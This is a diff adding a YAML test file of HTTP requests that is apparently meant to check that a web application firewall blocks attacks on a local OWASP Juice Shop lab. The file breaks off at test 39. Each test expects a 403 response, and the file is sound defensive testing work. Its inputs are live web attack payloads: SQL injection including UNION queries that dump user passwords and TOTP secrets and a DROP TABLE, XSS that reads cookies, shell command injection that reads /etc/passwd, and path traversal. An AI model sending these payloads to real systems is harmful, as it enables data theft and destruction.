@@ -1,0 +1,1008 @@
+---
+meta:
+  author: "DefenseLoop"
+  description: "승인된 시험 페이로드(직접 작성)"
+  name: "attack.yaml"
+  tags:
+    - "attack"
+rule_id: 300
+tests:
+  - test_id: 1
+    desc: "SQL 인젝션(검색): ' OR 1=1--"
+    tags:
+      - "attack"
+      - "sqli"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "GET"
+          uri: "/rest/products/search?q=%27%20OR%201%3D1--"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            X-DefenseLoop-Test-Id: "attack-0001"
+        output:
+          status: 403
+  - test_id: 2
+    desc: "SQL 인젝션(로그인): ' OR 1=1--"
+    tags:
+      - "attack"
+      - "sqli"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "POST"
+          uri: "/rest/user/login"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            X-DefenseLoop-Test-Id: "attack-0002"
+            Content-Type: "application/json"
+          data: "{\"email\":\"' OR 1=1--\",\"password\":\"Summer2026\"}"
+        output:
+          status: 403
+  - test_id: 3
+    desc: "SQL 인젝션(검색): ' OR '1'='1"
+    tags:
+      - "attack"
+      - "sqli"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "GET"
+          uri: "/rest/products/search?q=%27%20OR%20%271%27%3D%271"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            X-DefenseLoop-Test-Id: "attack-0003"
+        output:
+          status: 403
+  - test_id: 4
+    desc: "SQL 인젝션(로그인): ' OR '1'='1"
+    tags:
+      - "attack"
+      - "sqli"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "POST"
+          uri: "/rest/user/login"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            X-DefenseLoop-Test-Id: "attack-0004"
+            Content-Type: "application/json"
+          data: "{\"email\":\"' OR '1'='1\",\"password\":\"juice-lover-77\"}"
+        output:
+          status: 403
+  - test_id: 5
+    desc: "SQL 인젝션(검색): admin@juice-sh.op'--"
+    tags:
+      - "attack"
+      - "sqli"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "GET"
+          uri: "/rest/products/search?q=admin%40juice-sh.op%27--"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            X-DefenseLoop-Test-Id: "attack-0005"
+        output:
+          status: 403
+  - test_id: 6
+    desc: "SQL 인젝션(로그인): admin@juice-sh.op'--"
+    tags:
+      - "attack"
+      - "sqli"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "POST"
+          uri: "/rest/user/login"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            X-DefenseLoop-Test-Id: "attack-0006"
+            Content-Type: "application/json"
+          data: "{\"email\":\"admin@juice-sh.op'--\",\"password\":\"blue.sky.88\"}"
+        output:
+          status: 403
+  - test_id: 7
+    desc: "SQL 인젝션(검색): ')) UNION SELECT id,email,password,role,deluxeToken,lastLoginIp,profileImage,totpSecret,isActive FROM Users--"
+    tags:
+      - "attack"
+      - "sqli"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "GET"
+          uri: "/rest/products/search?q=%27%29%29%20UNION%20SELECT%20id%2Cemail%2Cpassword%2Crole%2CdeluxeToken%2ClastLoginIp%2CprofileImage%2CtotpSecret%2CisActive%20FROM%20Users--"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            X-DefenseLoop-Test-Id: "attack-0007"
+        output:
+          status: 403
+  - test_id: 8
+    desc: "SQL 인젝션(로그인): ')) UNION SELECT id,email,password,role,deluxeToken,lastLoginIp,profileImage,totpSecret,isActive FROM Users--"
+    tags:
+      - "attack"
+      - "sqli"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "POST"
+          uri: "/rest/user/login"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            X-DefenseLoop-Test-Id: "attack-0008"
+            Content-Type: "application/json"
+          data: "{\"email\":\"')) UNION SELECT id,email,password,role,deluxeToken,lastLoginIp,profileImage,totpSecret,isActive FROM Users--\",\"password\":\"qwerty1234\"}"
+        output:
+          status: 403
+  - test_id: 9
+    desc: "SQL 인젝션(검색): 1' AND 1=(SELECT COUNT(*) FROM sqlite_master)--"
+    tags:
+      - "attack"
+      - "sqli"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "GET"
+          uri: "/rest/products/search?q=1%27%20AND%201%3D%28SELECT%20COUNT%28%2A%29%20FROM%20sqlite_master%29--"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            X-DefenseLoop-Test-Id: "attack-0009"
+        output:
+          status: 403
+  - test_id: 10
+    desc: "SQL 인젝션(로그인): 1' AND 1=(SELECT COUNT(*) FROM sqlite_master)--"
+    tags:
+      - "attack"
+      - "sqli"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "POST"
+          uri: "/rest/user/login"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            X-DefenseLoop-Test-Id: "attack-0010"
+            Content-Type: "application/json"
+          data: "{\"email\":\"1' AND 1=(SELECT COUNT(*) FROM sqlite_master)--\",\"password\":\"blue.sky.88\"}"
+        output:
+          status: 403
+  - test_id: 11
+    desc: "SQL 인젝션(검색): '; DROP TABLE Users;--"
+    tags:
+      - "attack"
+      - "sqli"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "GET"
+          uri: "/rest/products/search?q=%27%3B%20DROP%20TABLE%20Users%3B--"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            X-DefenseLoop-Test-Id: "attack-0011"
+        output:
+          status: 403
+  - test_id: 12
+    desc: "SQL 인젝션(로그인): '; DROP TABLE Users;--"
+    tags:
+      - "attack"
+      - "sqli"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "POST"
+          uri: "/rest/user/login"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            X-DefenseLoop-Test-Id: "attack-0012"
+            Content-Type: "application/json"
+          data: "{\"email\":\"'; DROP TABLE Users;--\",\"password\":\"Pa55word\"}"
+        output:
+          status: 403
+  - test_id: 13
+    desc: "SQL 인젝션(검색): ' UNION SELECT sql FROM sqlite_master--"
+    tags:
+      - "attack"
+      - "sqli"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "GET"
+          uri: "/rest/products/search?q=%27%20UNION%20SELECT%20sql%20FROM%20sqlite_master--"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            X-DefenseLoop-Test-Id: "attack-0013"
+        output:
+          status: 403
+  - test_id: 14
+    desc: "SQL 인젝션(로그인): ' UNION SELECT sql FROM sqlite_master--"
+    tags:
+      - "attack"
+      - "sqli"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "POST"
+          uri: "/rest/user/login"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            X-DefenseLoop-Test-Id: "attack-0014"
+            Content-Type: "application/json"
+          data: "{\"email\":\"' UNION SELECT sql FROM sqlite_master--\",\"password\":\"Pa55word\"}"
+        output:
+          status: 403
+  - test_id: 15
+    desc: "XSS(검색): <script>alert(1)</script>"
+    tags:
+      - "attack"
+      - "xss"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "GET"
+          uri: "/rest/products/search?q=%3Cscript%3Ealert%281%29%3C%2Fscript%3E"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            X-DefenseLoop-Test-Id: "attack-0015"
+        output:
+          status: 403
+  - test_id: 16
+    desc: "XSS(리뷰): <script>alert(1)</script>"
+    tags:
+      - "attack"
+      - "xss"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "PUT"
+          uri: "/rest/products/13/reviews"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            X-DefenseLoop-Test-Id: "attack-0016"
+            Content-Type: "application/json"
+          data: "{\"message\":\"<script>alert(1)</script>\",\"author\":\"anonymous\"}"
+        output:
+          status: 403
+  - test_id: 17
+    desc: "XSS(검색): <iframe src=\"javascript:alert(`xss`)\">"
+    tags:
+      - "attack"
+      - "xss"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "GET"
+          uri: "/rest/products/search?q=%3Ciframe%20src%3D%22javascript%3Aalert%28%60xss%60%29%22%3E"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            X-DefenseLoop-Test-Id: "attack-0017"
+        output:
+          status: 403
+  - test_id: 18
+    desc: "XSS(리뷰): <iframe src=\"javascript:alert(`xss`)\">"
+    tags:
+      - "attack"
+      - "xss"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "PUT"
+          uri: "/rest/products/1/reviews"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            X-DefenseLoop-Test-Id: "attack-0018"
+            Content-Type: "application/json"
+          data: "{\"message\":\"<iframe src=\\\"javascript:alert(`xss`)\\\">\",\"author\":\"anonymous\"}"
+        output:
+          status: 403
+  - test_id: 19
+    desc: "XSS(검색): <img src=x onerror=alert(1)>"
+    tags:
+      - "attack"
+      - "xss"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "GET"
+          uri: "/rest/products/search?q=%3Cimg%20src%3Dx%20onerror%3Dalert%281%29%3E"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            X-DefenseLoop-Test-Id: "attack-0019"
+        output:
+          status: 403
+  - test_id: 20
+    desc: "XSS(리뷰): <img src=x onerror=alert(1)>"
+    tags:
+      - "attack"
+      - "xss"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "PUT"
+          uri: "/rest/products/17/reviews"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            X-DefenseLoop-Test-Id: "attack-0020"
+            Content-Type: "application/json"
+          data: "{\"message\":\"<img src=x onerror=alert(1)>\",\"author\":\"anonymous\"}"
+        output:
+          status: 403
+  - test_id: 21
+    desc: "XSS(검색): <svg/onload=alert(document.cookie)>"
+    tags:
+      - "attack"
+      - "xss"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "GET"
+          uri: "/rest/products/search?q=%3Csvg%2Fonload%3Dalert%28document.cookie%29%3E"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            X-DefenseLoop-Test-Id: "attack-0021"
+        output:
+          status: 403
+  - test_id: 22
+    desc: "XSS(리뷰): <svg/onload=alert(document.cookie)>"
+    tags:
+      - "attack"
+      - "xss"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "PUT"
+          uri: "/rest/products/22/reviews"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            X-DefenseLoop-Test-Id: "attack-0022"
+            Content-Type: "application/json"
+          data: "{\"message\":\"<svg/onload=alert(document.cookie)>\",\"author\":\"anonymous\"}"
+        output:
+          status: 403
+  - test_id: 23
+    desc: "XSS(검색): \"><script>alert(1)</script>"
+    tags:
+      - "attack"
+      - "xss"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "GET"
+          uri: "/rest/products/search?q=%22%3E%3Cscript%3Ealert%281%29%3C%2Fscript%3E"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            X-DefenseLoop-Test-Id: "attack-0023"
+        output:
+          status: 403
+  - test_id: 24
+    desc: "XSS(리뷰): \"><script>alert(1)</script>"
+    tags:
+      - "attack"
+      - "xss"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "PUT"
+          uri: "/rest/products/5/reviews"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            X-DefenseLoop-Test-Id: "attack-0024"
+            Content-Type: "application/json"
+          data: "{\"message\":\"\\\"><script>alert(1)</script>\",\"author\":\"anonymous\"}"
+        output:
+          status: 403
+  - test_id: 25
+    desc: "XSS(검색): javascript:alert(1)"
+    tags:
+      - "attack"
+      - "xss"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "GET"
+          uri: "/rest/products/search?q=javascript%3Aalert%281%29"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            X-DefenseLoop-Test-Id: "attack-0025"
+        output:
+          status: 403
+  - test_id: 26
+    desc: "XSS(리뷰): javascript:alert(1)"
+    tags:
+      - "attack"
+      - "xss"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "PUT"
+          uri: "/rest/products/15/reviews"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            X-DefenseLoop-Test-Id: "attack-0026"
+            Content-Type: "application/json"
+          data: "{\"message\":\"javascript:alert(1)\",\"author\":\"anonymous\"}"
+        output:
+          status: 403
+  - test_id: 27
+    desc: "명령 주입(검색): ; cat /etc/passwd"
+    tags:
+      - "attack"
+      - "cmdi"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "GET"
+          uri: "/rest/products/search?q=%3B%20cat%20%2Fetc%2Fpasswd"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            X-DefenseLoop-Test-Id: "attack-0027"
+        output:
+          status: 403
+  - test_id: 28
+    desc: "명령 주입(리뷰): ; cat /etc/passwd"
+    tags:
+      - "attack"
+      - "cmdi"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "PUT"
+          uri: "/rest/products/17/reviews"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            X-DefenseLoop-Test-Id: "attack-0028"
+            Content-Type: "application/json"
+          data: "{\"message\":\"; cat /etc/passwd\",\"author\":\"anonymous\"}"
+        output:
+          status: 403
+  - test_id: 29
+    desc: "명령 주입(검색): | id"
+    tags:
+      - "attack"
+      - "cmdi"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "GET"
+          uri: "/rest/products/search?q=%7C%20id"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            X-DefenseLoop-Test-Id: "attack-0029"
+        output:
+          status: 403
+  - test_id: 30
+    desc: "명령 주입(리뷰): | id"
+    tags:
+      - "attack"
+      - "cmdi"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "PUT"
+          uri: "/rest/products/16/reviews"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            X-DefenseLoop-Test-Id: "attack-0030"
+            Content-Type: "application/json"
+          data: "{\"message\":\"| id\",\"author\":\"anonymous\"}"
+        output:
+          status: 403
+  - test_id: 31
+    desc: "명령 주입(검색): `id`"
+    tags:
+      - "attack"
+      - "cmdi"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "GET"
+          uri: "/rest/products/search?q=%60id%60"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            X-DefenseLoop-Test-Id: "attack-0031"
+        output:
+          status: 403
+  - test_id: 32
+    desc: "명령 주입(리뷰): `id`"
+    tags:
+      - "attack"
+      - "cmdi"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "PUT"
+          uri: "/rest/products/16/reviews"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            X-DefenseLoop-Test-Id: "attack-0032"
+            Content-Type: "application/json"
+          data: "{\"message\":\"`id`\",\"author\":\"anonymous\"}"
+        output:
+          status: 403
+  - test_id: 33
+    desc: "명령 주입(검색): $(whoami)"
+    tags:
+      - "attack"
+      - "cmdi"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "GET"
+          uri: "/rest/products/search?q=%24%28whoami%29"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            X-DefenseLoop-Test-Id: "attack-0033"
+        output:
+          status: 403
+  - test_id: 34
+    desc: "명령 주입(리뷰): $(whoami)"
+    tags:
+      - "attack"
+      - "cmdi"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "PUT"
+          uri: "/rest/products/8/reviews"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            X-DefenseLoop-Test-Id: "attack-0034"
+            Content-Type: "application/json"
+          data: "{\"message\":\"$(whoami)\",\"author\":\"anonymous\"}"
+        output:
+          status: 403
+  - test_id: 35
+    desc: "명령 주입(검색): && ping -c 1 127.0.0.1"
+    tags:
+      - "attack"
+      - "cmdi"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "GET"
+          uri: "/rest/products/search?q=%26%26%20ping%20-c%201%20127.0.0.1"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            X-DefenseLoop-Test-Id: "attack-0035"
+        output:
+          status: 403
+  - test_id: 36
+    desc: "명령 주입(리뷰): && ping -c 1 127.0.0.1"
+    tags:
+      - "attack"
+      - "cmdi"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "PUT"
+          uri: "/rest/products/17/reviews"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            X-DefenseLoop-Test-Id: "attack-0036"
+            Content-Type: "application/json"
+          data: "{\"message\":\"&& ping -c 1 127.0.0.1\",\"author\":\"anonymous\"}"
+        output:
+          status: 403
+  - test_id: 37
+    desc: "경로 조작: /ftp/..%2f..%2f..%2f..%2fetc%2fpasswd"
+    tags:
+      - "attack"
+      - "traversal"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "GET"
+          uri: "/ftp/..%2f..%2f..%2f..%2fetc%2fpasswd"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            X-DefenseLoop-Test-Id: "attack-0037"
+        output:
+          status: 403
+  - test_id: 38
+    desc: "경로 조작: /ftp/legal.md%2500.pdf"
+    tags:
+      - "attack"
+      - "traversal"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "GET"
+          uri: "/ftp/legal.md%2500.pdf"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            X-DefenseLoop-Test-Id: "attack-0038"
+        output:
+          status: 403
+  - test_id: 39
+    desc: "경로 조작: /ftp/package.json.bak%2500.md"
+    tags:
